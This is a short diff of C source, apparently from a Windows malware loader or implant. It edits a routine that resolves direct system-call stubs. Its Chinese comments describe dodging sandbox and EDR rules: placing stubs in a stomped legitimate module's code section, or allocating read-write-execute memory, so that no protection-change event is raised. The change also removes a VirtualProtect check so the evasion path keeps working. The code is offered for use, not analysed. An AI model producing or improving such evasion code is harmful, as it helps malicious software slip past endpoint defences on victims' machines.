@@ -76,15 +76,14 @@ static BOOL ResolveSyscallEntry(SYSCALL_ENTRY* entry, HMODULE hNtdll, ULONG hash
 	if (ssn == 0)
 		return FALSE;
 
-	if (!ApiWin->VirtualProtect)
-		return FALSE;
-
 	/* 关键：不要"先 RW 再改成 RX"。沙盒/EDR 有一条通用规则就是
-	   "把非系统分配改成只读可执行"（本次实测被抓：protection=0x20 PAGE_EXECUTE_READ），
+	   "把非系统分配改成只读可执行"（实测被抓：protection=0x20 PAGE_EXECUTE_READ），
 	   判为运行时代码生成。两条规避路径，按优先级：
 	     ① 踩踏池（模块 .text 内部，StompInit 时一次性 RWX）——代码落在合法模块里，
 	        既没有私有可执行分配，也没有保护属性变更；
-	     ② 退化路径：直接 PAGE_EXECUTE_READWRITE 一次性分配，仍然不产生"改保护"事件。 */
+	     ② 退化路径：直接 PAGE_EXECUTE_READWRITE 一次性分配，不产生"改保护"事件。
+	   注意：这条路径不再调用 VirtualProtect，因此下面也不再要求它已解析
+	   （否则会在解析失败的机器上静默禁用系统调用）。 */
 	BYTE* stub = NULL;
 #ifdef USE_MODULE_STOMPING
 	stub = (BYTE*)StompAlloc(SYSCALL_STUB_SIZE);
